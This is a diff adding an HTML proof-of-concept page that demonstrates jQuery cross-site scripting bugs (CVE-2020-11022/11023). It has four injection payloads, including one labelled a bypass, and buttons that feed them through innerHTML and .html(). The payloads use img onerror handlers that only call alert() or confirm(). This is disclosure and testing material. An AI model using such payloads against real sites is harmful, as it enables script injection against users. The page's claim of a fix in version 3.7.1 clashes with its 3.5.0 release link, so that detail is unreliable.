@@ -1,0 +1,49 @@
+
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="utf-8">
+    <title>jQuery XSS Examples (CVE-2020-11022/CVE-2020-11023)</title>
+    <script src="//cdnjs.cloudflare.com/ajax/libs/jquery/3.7.1/jquery.js"></script>
+</head>
+<body>
+<script>
+function test(n,jq){
+    sanitizedHTML = document.getElementById('poc'+n).innerHTML;
+    if(jq){
+        $('#div').html(sanitizedHTML);
+    }else{
+        div.innerHTML=sanitizedHTML;
+    }
+}
+</script>
+<h1>BYPASS | jQuery XSS Examples (CVE-2020-11022/CVE-2020-11023)</h1>
+<p>PoCs of XSS bugs fixed in <a href="//blog.jquery.com/2020/04/10/jquery-3-5-0-released/">jQuery 3.7.1</a>. You can find the details in my blog post: <a href="//mksben.l0.cm/2020/05/jquery3.5.0-xss.html">English</a> / <a href="//masatokinugawa.l0.cm/2020/05/jquery3.5.0-xss.html">日本語</a></p>
+
+<h2>PoC 1</h2>
+<button onclick="test(1)">Assign to innerHTML</button> <button onclick="test(1,true)">Append via .html()</button>
+<xmp id="poc1">
+<style><style /><img src=x onerror=alert(1)> 
+</xmp>
+
+<h2>PoC 2 (Only jQuery 3.x affected)</h2>
+<button onclick="test(2)">Assign to innerHTML</button> <button onclick="test(2,true)">Append via .html()</button>
+<xmp id="poc2">
+<img alt="<x" title="/><img src=x onerror=alert(1)>">
+</xmp>
+
+<h2>PoC 2.BYPASS </h2>
+<button onclick="test(3)">Assign to innerHTML</button> <button onclick="test(3,true)">Append via .html()</button>
+<xmp id="poc3">
+<img onerror="javascript:alert('[santiko1986@wearehackerone.com] | XSS bypass of CVE-2020-11022/CVE-2020-11023')" src="x" alt="<hacked" title="/><img src=x onerror=confirm(1)">
+</xmp>
+
+<h2>PoC 4</h2>
+<button onclick="test(4)">Assign to innerHTML</button> <button onclick="test(4,true)">Append via .html()</button>
+<xmp id="poc4">
+<option><style></option></select><img src=x onerror=alert(1)></style>
+</xmp>
+
+<div id="div"></div>
+</body>
+</html>
